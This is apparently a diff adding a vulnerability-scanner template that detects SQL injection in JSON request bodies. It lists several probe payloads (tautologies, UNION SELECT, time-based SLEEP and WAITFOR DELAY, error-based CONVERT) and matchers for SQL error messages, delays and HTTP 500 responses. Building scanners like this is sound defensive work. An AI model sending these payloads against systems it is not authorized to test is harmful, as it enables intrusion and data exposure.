@@ -1,0 +1,41 @@
+id: sqli-json-body
+
+info:
+  name: 'SQL Injection via JSON Request Body'
+  severity: 'high'
+  description: |
+    REST API JSON 요청 본문에서 발생하는 SQLi 탐지.
+    {"id":"1'"} 형태로 JSON 값에 페이로드 삽입.
+
+definition:
+  method: ['POST', 'PUT']
+  position: ['body']
+
+payloads:
+  - "1'"
+  - "1 OR 1=1"
+  - "1' OR '1'='1"
+  - "1' AND SLEEP(5)--"
+  - "1 UNION SELECT NULL--"
+  - "'; WAITFOR DELAY '0:0:5'--"
+  - "1' AND 1=CONVERT(int,@@version)--"
+
+matchers-condition: or
+
+matchers:
+  - type: word
+    words:
+      - 'you have an error in your sql syntax'
+      - 'warning: mysql'
+      - 'ora-'
+      - 'unclosed quotation mark'
+      - 'syntax error'
+      - 'sql error'
+      - 'invalid query'
+
+  - type: time
+    delay: 5
+
+  - type: status
+    status:
+      - 500
